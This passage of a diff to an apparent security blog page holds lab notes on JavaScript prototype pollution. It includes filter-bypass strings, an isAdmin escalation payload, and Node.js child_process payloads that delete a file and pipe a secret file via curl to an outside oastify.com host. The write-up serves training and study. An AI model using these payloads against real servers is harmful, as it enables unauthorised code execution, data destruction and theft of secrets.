class="punctuation">:</span> <span class="string">&quot;BU1 1RP&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;country&quot;</span><span class="punctuation">:</span> <span class="string">&quot;UK&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;sessionId&quot;</span><span class="punctuation">:</span> <span class="string">&quot;in1gBgf219ibnRiQgX2TWBVjrK808olK&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;__proto__&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;json spaces&quot;</span><span class="punctuation">:</span> <span class="number">3</span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Tweaking body-parser:<code>content-type</code></li>
 </ul>
-<pre><code class="language-json">{
-  &quot;address_line_1&quot;: &quot;+AEgAZQBsAGwAbwAgACgAIABXAG8AcgBsAGQAIQAg5L2g5aW9ACAA8J+Mjw-&quot;,
-  &quot;address_line_2&quot;: &quot;One Wiener Way&quot;,
-  &quot;city&quot;: &quot;Wienerville&quot;,
-  &quot;postcode&quot;: &quot;BU1 1RP&quot;,
-  &quot;country&quot;: &quot;UK&quot;,
-  &quot;sessionId&quot;: &quot;ZH3bo0oZfag2nB6Una1u5xNt4qtS9bEo&quot;,
-  &quot;_proto__&quot;: {
-    &quot;content-type&quot;: &quot;application/json;charset=UTF-7&quot;
-  }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;address_line_1&quot;</span><span class="punctuation">:</span> <span class="string">&quot;+AEgAZQBsAGwAbwAgACgAIABXAG8AcgBsAGQAIQAg5L2g5aW9ACAA8J+Mjw-&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;address_line_2&quot;</span><span class="punctuation">:</span> <span class="string">&quot;One Wiener Way&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;city&quot;</span><span class="punctuation">:</span> <span class="string">&quot;Wienerville&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;postcode&quot;</span><span class="punctuation">:</span> <span class="string">&quot;BU1 1RP&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;country&quot;</span><span class="punctuation">:</span> <span class="string">&quot;UK&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;sessionId&quot;</span><span class="punctuation">:</span> <span class="string">&quot;ZH3bo0oZfag2nB6Una1u5xNt4qtS9bEo&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;_proto__&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;content-type&quot;</span><span class="punctuation">:</span> <span class="string">&quot;application/json;charset=UTF-7&quot;</span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="bypassing-filters">Bypassing filters</h3>
+<h3 id="bypassing-filters"><a href="#bypassing-filters" class="headerlink" title="bypassing-filters"></a>Bypassing filters</h3>
 <hr>
 <ul>
 <li>Replacing filter common bypass-:</li>
 </ul>
-<pre><code>__pro__proto__to__
-consconstructortructor.proprototypetotype
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">__pro__proto__to__</span><br><span class="line">consconstructortructor.proprototypetotype</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Lab bypass with <code>constructor.prototype</code></li>
 </ul>
-<pre><code class="language-json">{
-  &quot;address_line_1&quot;: &quot;Wiener HQ&quot;,
-  &quot;address_line_2&quot;: &quot;One Wiener Way&quot;,
-  &quot;city&quot;: &quot;Wienerville&quot;,
-  &quot;postcode&quot;: &quot;BU1 1RP&quot;,
-  &quot;country&quot;: &quot;UK&quot;,
-  &quot;sessionId&quot;: &quot;aXi5nNBtlbVU0fVoKld6V7B4lVfH0jpO&quot;,
-  &quot;constructor&quot;: {
-    &quot;prototype&quot;: {
-      &quot;isAdmin&quot;: true
-    }
-  }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;address_line_1&quot;</span><span class="punctuation">:</span> <span class="string">&quot;Wiener HQ&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;address_line_2&quot;</span><span class="punctuation">:</span> <span class="string">&quot;One Wiener Way&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;city&quot;</span><span class="punctuation">:</span> <span class="string">&quot;Wienerville&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;postcode&quot;</span><span class="punctuation">:</span> <span class="string">&quot;BU1 1RP&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;country&quot;</span><span class="punctuation">:</span> <span class="string">&quot;UK&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;sessionId&quot;</span><span class="punctuation">:</span> <span class="string">&quot;aXi5nNBtlbVU0fVoKld6V7B4lVfH0jpO&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;constructor&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;prototype&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">      <span class="attr">&quot;isAdmin&quot;</span><span class="punctuation">:</span> <span class="literal"><span class="keyword">true</span></span></span><br><span class="line">    <span class="punctuation">&#125;</span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Proof-:</li>
-</ul>
-<img width="1501" height="749" alt="image" src="https://github.com/user-attachments/assets/a759ea1c-ef7d-4552-94c7-248ecad92438" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/a759ea1c-ef7d-4552-94c7-248ecad92438'><img width="1501" height="749" alt="image" src="https://github.com/user-attachments/assets/a759ea1c-ef7d-4552-94c7-248ecad92438" />
 <hr>
-<h3 id="remote-code-execution">Remote COde Execution</h3>
+<h3 id="remote-code-execution"><a href="#remote-code-execution" class="headerlink" title="remote-code-execution"></a>Remote COde Execution</h3>
 <hr>
 <ul>
 <li>Lastly, prototype pollution leads to nodejs RCE  in relation to server side unlike DOM XSS on client side.</li>
 <li>It can occur in the <code>child_process</code> module which can be detected with Burp collaborator.The NODE_OPTIONS environment variable enables you to define a string of command-line arguments that should be used by default whenever you start a new Node process. As this is also a property on the env object, you can potentially control this via prototype pollution if it is undefined.Some of Node's functions for creating new child processes accept an optional shell property, which enables developers to set a specific shell, such as bash, in which to run commands. By combining this with a malicious <code>NODE_OPTIONS</code> property, you can pollute the prototype in a way that causes an interaction with Burp Collaborator whenever a new Node process is created:</li>
 </ul>
-<pre><code class="language-json">{
-&quot;__proto__&quot;: {
-    &quot;shell&quot;:&quot;node&quot;,
-    &quot;NODE_OPTIONS&quot;:&quot;--inspect=YOUR-COLLABORATOR-ID.oastify.com\&quot;\&quot;.oastify\&quot;\&quot;.com&quot;
-}
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line"><span class="attr">&quot;__proto__&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;shell&quot;</span><span class="punctuation">:</span><span class="string">&quot;node&quot;</span><span class="punctuation">,</span></span><br><span class="line">    <span class="attr">&quot;NODE_OPTIONS&quot;</span><span class="punctuation">:</span><span class="string">&quot;--inspect=YOUR-COLLABORATOR-ID.oastify.com\&quot;\&quot;.oastify\&quot;\&quot;.com&quot;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>Remote code execution with <code>child_process.fork()</code> and <code>child_process.spawn()</code>-:</li>
 <li>Methods such as child_process.spawn() and child_process.fork() enable developers to create new Node subprocesses. The fork() method accepts an options object in which one of the potential options is the execArgv property. This is an array of strings containing command-line arguments that should be used when spawning the child process. If it's left undefined by the developers, this potentially also means it can be controlled via prototype pollution.</li>
 <li>As this gadget lets you directly control the command-line arguments, this gives you access to some attack vectors that wouldn't be possible using NODE_OPTIONS. Of particular interest is the --eval argument, which enables you to pass in arbitrary JavaScript that will be executed by the child process. This can be quite powerful, even enabling you to load additional modules into the environment:</li>
 </ul>
-<pre><code class="language-json">&quot;execArgv&quot;: [
-    &quot;--eval=require('&lt;module&gt;')&quot;
-]
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line"><span class="attr">&quot;execArgv&quot;</span><span class="punctuation">:</span> <span class="punctuation">[</span></span><br><span class="line">    <span class="string">&quot;--eval=require(&#x27;&lt;module&gt;&#x27;)&quot;</span></span><br><span class="line"><span class="punctuation">]</span></span><br></pre></td></tr></table></figure>
 <ul>
 <li>It also applies to <code>child_process.spawn()</code></li>
 <li>Lab <a target="_blank" rel="noopener" href="https://nodejs.org/api/child_process.html">child_process's docs</a>-:</li>
 </ul>
-<pre><code class="language-json">{
-  &quot;address_line_1&quot;: &quot;Wiener HQ&quot;,
-  &quot;address_line_2&quot;: &quot;One Wiener Way&quot;,
-  &quot;city&quot;: &quot;Wienerville&quot;,
-  &quot;postcode&quot;: &quot;BU1 1RP&quot;,
-  &quot;country&quot;: &quot;UK&quot;,
-  &quot;sessionId&quot;: &quot;9hBiJF55gLMXiljYtkhTWhYIpTRFl4VQ&quot;,
-  &quot;constructor&quot;: {
-    &quot;prototype&quot;: {
-      &quot;execArgv&quot;: [
-        &quot;--eval=require(node:child_process).spawn(rm,[/home/carlos/morale.txt])&quot;
-      ]
-    }
-  }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;address_line_1&quot;</span><span class="punctuation">:</span> <span class="string">&quot;Wiener HQ&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;address_line_2&quot;</span><span class="punctuation">:</span> <span class="string">&quot;One Wiener Way&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;city&quot;</span><span class="punctuation">:</span> <span class="string">&quot;Wienerville&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;postcode&quot;</span><span class="punctuation">:</span> <span class="string">&quot;BU1 1RP&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;country&quot;</span><span class="punctuation">:</span> <span class="string">&quot;UK&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;sessionId&quot;</span><span class="punctuation">:</span> <span class="string">&quot;9hBiJF55gLMXiljYtkhTWhYIpTRFl4VQ&quot;</span><span class="punctuation">,</span></span><br><span class="line">  <span class="attr">&quot;constructor&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;prototype&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">      <span class="attr">&quot;execArgv&quot;</span><span class="punctuation">:</span> <span class="punctuation">[</span></span><br><span class="line">        <span class="string">&quot;--eval=require(node:child_process).spawn(rm,[/home/carlos/morale.txt])&quot;</span></span><br><span class="line">      <span class="punctuation">]</span></span><br><span class="line">    <span class="punctuation">&#125;</span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <hr>
-<h3 id="remote-code-execution-via-child-process-execsync">Remote code execution via child_process.execSync()</h3>
+<h3 id="remote-code-execution-via-child-process-execsync"><a href="#remote-code-execution-via-child-process-execsync" class="headerlink" title="remote-code-execution-via-child-process-execsync"></a>Remote code execution via child_process.execSync()</h3>
 <hr>
 <ul>
 <li>Just like <code>fork()</code> which accepts the <code>execArgv</code>, <code>execSync</code> accepts the options argument which can be polluted.Image's sauce is from the documentation</li>
-</ul>
-<img width="813" height="576" alt="image" src="https://github.com/user-attachments/assets/479ab773-5b4f-4362-83c2-25edd91db428" />
+</ul class='item-img' data-src='https://github.com/user-attachments/assets/479ab773-5b4f-4362-83c2-25edd91db428'><img width="813" height="576" alt="image" src="https://github.com/user-attachments/assets/479ab773-5b4f-4362-83c2-25edd91db428" />
 <ul>
 <li>
 <p>Although this doesn't accept an execArgv property, you can still inject system commands into a running child process by simultaneously polluting both the shell and input properties-:</p>
@@ -923,111 +455,10 @@ consconstructortructor.proprototypetotype
 <p>Example-:</p>
 </li>
 </ul>
-<pre><code>&quot;shell&quot;:&quot;vim&quot;,
-&quot;input&quot;:&quot;:! &lt;command&gt;\n&quot;
-</code></pre>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">&quot;shell&quot;:&quot;vim&quot;,</span><br><span class="line">&quot;input&quot;:&quot;:! &lt;command&gt;\n&quot;</span><br></pre></td></tr></table></figure>
 <ul>
 <li>Lab(Solved by using 'vim &quot;:!sh -c ''&quot;)-:</li>
 </ul>
-<pre><code class="language-json">{
-  &quot;constructor&quot;: {
-    &quot;prototype&quot;: {
-      &quot;shell&quot;: &quot;vim&quot;,
-      &quot;input&quot;: &quot;:! sh -c cat /home/carlos/secret | curl z993grzca1i7deezwsccp9qvcmid6gu5.oastify.com/ -d @- \n&quot;
-    }
-  }
-}
-</code></pre>
+<figure class="highlight json"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line"><span class="punctuation">&#123;</span></span><br><span class="line">  <span class="attr">&quot;constructor&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">    <span class="attr">&quot;prototype&quot;</span><span class="punctuation">:</span> <span class="punctuation">&#123;</span></span><br><span class="line">      <span class="attr">&quot;shell&quot;</span><span class="punctuation">:</span> <span class="string">&quot;vim&quot;</span><span class="punctuation">,</span></span><br><span class="line">      <span class="attr">&quot;input&quot;</span><span class="punctuation">:</span> <span class="string">&quot;:! sh -c cat /home/carlos/secret | curl z993grzca1i7deezwsccp9qvcmid6gu5.oastify.com/ -d @- \n&quot;</span></span><br><span class="line">    <span class="punctuation">&#125;</span></span><br><span class="line">  <span class="punctuation">&#125;</span></span><br><span class="line"><span class="punctuation">&#125;</span></span><br></pre></td></tr></table></figure>
 <hr>
-
-              
-              <footer class="site-foot">
-                <span>&copy; 2027 SENSEIXENUS</span>
-                <button class="foot-top" type="button" id="toTop">&uarr; Top</button>
-              </footer>
-            </section>
-          </div>
-
-        </div>
-      </main>
-    </div>
-  </div>
-
-  <canvas class="hail" id="hail" aria-hidden="true"></canvas>
-
-  <nav class="taskbar" aria-label="Taskbar">
-    <button class="start-orb" type="button" id="startBtn" aria-label="Open Start menu" aria-expanded="false">
-      <span class="orb-glass"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg></span>
-    </button>
-    <span class="tb-sep" aria-hidden="true"></span>
-    <button class="task is-open" type="button" id="taskWin" aria-label="File Explorer">
-      <svg class="task-icon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg>
-      <span class="task-label">File Explorer</span>
-    </button>
-
-    <div class="tray">
-      <button class="tray-toggle" type="button" id="themeToggle" aria-label="Switch to storm mode" aria-pressed="false" title="Storm mode">
-        <svg class="icon-moon" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-moon"/></svg>
-        <svg class="icon-sun" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-sun"/></svg>
-      </button>
-      <span class="tray-clock"><span id="clockTime">--:-- --</span><span id="clockDate">--/--/----</span></span>
-      <button class="show-desktop" type="button" id="showDesktop" aria-label="Show desktop" title="Show desktop"></button>
-    </div>
-  </nav>
-
-  <div class="start-menu" id="startMenu" aria-hidden="true">
-    <div class="sm-left">
-      <a class="sm-item" href="/"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-folder"/></svg><span>Home</span></a>
-      <a class="sm-item" href="/#notes"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Notes</span></a>
-      <a class="sm-item" href="/#tryhackme"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>TryHackMe</span></a>
-      <a class="sm-item" href="/#hack-the-box"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-term"/></svg><span>Hack The Box</span></a>
-      <a class="sm-item" href="/#articles"><svg class="sm-i" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-doc"/></svg><span>Articles</span></a>
-      <a class="sm-item" href="/#proving-grounds"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>Proving Grounds</span></a>
-      <a class="sm-item" href="/#vulnhub"><svg class="sm-i" viewBox="0 0 24 24" aria-hidden="true"><use href="#i-shield"/></svg><span>VulnHub</span></a>
-    </div>
-    <div class="sm-right">
-      <div class="sm-user">
-        <span class="sm-avatar"><svg viewBox="0 0 48 48" aria-hidden="true"><use href="#i-cat"/></svg></span>
-        <span class="sm-usertext"><strong>SENSEIXENUS</strong><small>root&#128128;senseicat:~#</small></span>
-      </div>
-      <div class="sm-sep" aria-hidden="true"></div>
-      <a class="sm-rlink" href="/Andrew_Olumide_Ayejuyo-6.pdf" target="_blank" rel="noopener">Resume</a>
-      <a class="sm-rlink" href="https://github.com/SENSEiXENUS" target="_blank" rel="noopener">GitHub</a>
-      <a class="sm-rlink" href="https://twitter.com/sense1xenus" target="_blank" rel="noopener">Twitter / X</a>
-      <div class="sm-shutdown">
-        <button type="button" class="sm-off" id="shutdownBtn"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-power"/></svg><span>Shut down</span></button>
-      </div>
-    </div>
-  </div>
-
-  <div class="modal" id="closeModal" aria-hidden="true">
-    <div class="dialog" role="dialog" aria-modal="true" aria-labelledby="dlgTitle">
-      <div class="dialog-title"><svg viewBox="0 0 24 24" aria-hidden="true"><use href="#i-win"/></svg><span>File Explorer</span><button class="dialog-x" type="button" data-close-modal aria-label="Close dialog">&times;</button></div>
-      <div class="dialog-body">
-        <svg class="dialog-icon" viewBox="0 0 48 48" aria-hidden="true"><use href="#i-info"/></svg>
-        <div>
-          <p id="dlgTitle" class="dialog-head">You can't close the internet.</p>
-          <p class="dialog-text">Minimize the window instead &mdash; the grind never stops.</p>
-        </div>
-      </div>
-      <div class="dialog-actions">
-        <button class="btn" type="button" data-close-modal>Cancel</button>
-        <button class="btn primary" type="button" id="confirmMin">Minimize</button>
-      </div>
-    </div>
-  </div>
-
-  <div class="shutdown-screen" id="shutdownScreen" aria-hidden="true">
-    <div class="shutdown-inner">
-      <div class="spinner" aria-hidden="true"></div>
-      <p class="shutdown-text" id="shutdownText">Shutting down&hellip;</p>
-      <button class="btn primary restart" type="button" id="restartBtn" hidden>Restart</button>
-    </div>
-  </div>
-
-  <div class="toast" id="toast" role="status" aria-live="polite"></div>
-
-  <script src="/assets/js/highlight.min.js?v=2026-12-21b" defer></script>
-  <script src="/assets/js/w7.js?v=2026-12-21b" defer></script>
-</body>
-</html>
+<div id="paginator"></div></div><div id="post-footer"><div id="pages"><div class="footer-link" style="width: 50%;text-align:right;border-right:1px #fe2 solid"><a href="/posts/ctf/Chronos-CTF/writeup.html">← Next CHRONOS-CTF</a></div><div class="footer-link" style="width: 50%;right:1px;border-left:1px #fe2 solid"><a href="/posts/Notes/Web/Nosql_injection.html">NOSQL Injection Prev →</a></div></div></div></div><div class="bottom-btn"><div><a class="i-top" id="to-top" onClick="scrolls.scrolltop();" title="To Top" style="opacity: 0; display: none;">∧ </a><a class="i-index" id="to-index" onClick="tocControl.change()" title="To Catalog"><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span><span class="tocBtnIconBar"></span></a><a class="i-color" id="color-mode" onClick="colorMode.change()" title="Change Theme"></a><a onclick="BgmControl()"><svg id="bgm-control" viewBox="0 0 30 34" fill="currentColor" style="width: 24px; transition: transform .3s;margin-top: 4px"><path d="M25.998 23.422V11.29h3.999v12.132h-3.999zM19.497 6.234h4.001v22.243h-4.001V6.234zM12.998.867h4v32.978h-4V.867zm-6.5 5.367h4.001v22.243H6.498V6.234zm-6.5 5.056h4v12.132h-4V11.29z"></path></svg><audio id="bgm" src="/audio/bgm.mp3" loop crossorigin="anonymous"> </audio></a></div></div></article><aside><div id="about"><a href="/" id="logo"><img src="/images/avatar.jpg" alt="root💀senseicat:~#" style="margin:0;border-radius:8px;"></a><h1 id="Dr"><a href="/">SENSEIXENUS</a></h1><div id="description"><p>Hack. Eat. Sleep. Repeat. — CTF writeups, offensive-security field notes, and vulnerability research by SENSEIXENUS.</p></div><div id="social-links"><a class="social" target="_blank" rel="noopener" href="https://github.com/SENSEiXENUS"><i class="fab fa-github" alt="GitHub"></i></a><a class="social" target="_blank" rel="noopener" href="https://twitter.com/sense1xenus"><i class="fab fa-twitter" alt="X"></i></a><a class="social" href="/atom.xml"><i class="fa fa-rss" alt="RSS"></i></a></div></div><div id="aside-block"><div id="toc-div"><h1>Catalog</h1><ol class="toc"><li class="toc-item toc-level-4"><a class="toc-link" href="#prototype-pollution"><span class="toc-number">1.</span> <span class="toc-text">Prototype Pollution</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#prototype-and-inheritance-in-javascript"><span class="toc-number">2.</span> <span class="toc-text">Prototype and Inheritance in Javascript</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#prototype-in-javascript"><span class="toc-number">3.</span> <span class="toc-text">Prototype in Javascript</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#accessing-an-object-s-prototype-using-proto"><span class="toc-number">4.</span> <span class="toc-text">Accessing an object&#39;s prototype using __proto__</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#how-the-vulnerabiity-arises"><span class="toc-number">5.</span> <span class="toc-text">How the vulnerabiity arises</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#components"><span class="toc-number">6.</span> <span class="toc-text">Components</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#client-side-prototype-pollution"><span class="toc-number">7.</span> <span class="toc-text">Client Side Prototype Pollution</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#lab-client-side-prototype-pollution-via-flawed-sanitization"><span class="toc-number">8.</span> <span class="toc-text">Lab-: Client-side prototype pollution via flawed sanitization</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#using-dom-invader-to-identify-prototype-pollution-in-third-party-libraries"><span class="toc-number">9.</span> <span class="toc-text">Using DOM Invader to identify prototype pollution in third party libraries</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#prototype-pollution-browser-apis"><span class="toc-number">10.</span> <span class="toc-text">Prototype Pollution Browser APIS</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#server-side-prototype-pollution"><span class="toc-number">11.</span> <span class="toc-text">Server-side Prototype Pollution</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#detecting-server-side-prototype-pollution-without-polluted-property-reflection"><span class="toc-number">12.</span> <span class="toc-text">Detecting server-side prototype pollution without polluted property reflection</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#bypassing-filters"><span class="toc-number">13.</span> <span class="toc-text">Bypassing filters</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#remote-code-execution"><span class="toc-number">14.</span> <span class="toc-text">Remote COde Execution</span></a></li><li class="toc-item toc-level-3"><a class="toc-link" href="#remote-code-execution-via-child-process-execsync"><span class="toc-number">15.</span> <span class="toc-text">Remote code execution via child_process.execSync()</span></a></li></ol></div></div><footer><nobr>Published with <a target="_blank" rel="noopener" href="http://hexo.io">Hexo</a></nobr><wbr><nobr> Theme <a target="_blank" rel="noopener" href="https://github.com/Yue-plus/hexo-theme-arknights">Arknights</a></nobr><wbr><nobr> by <a target="_blank" rel="noopener" href="https://github.com/Yue-plus">Yue_plus</a></nobr></footer></aside></main><canvas id="canvas-dust"></canvas><script defer src="/js/slide.js"></script></body></html>
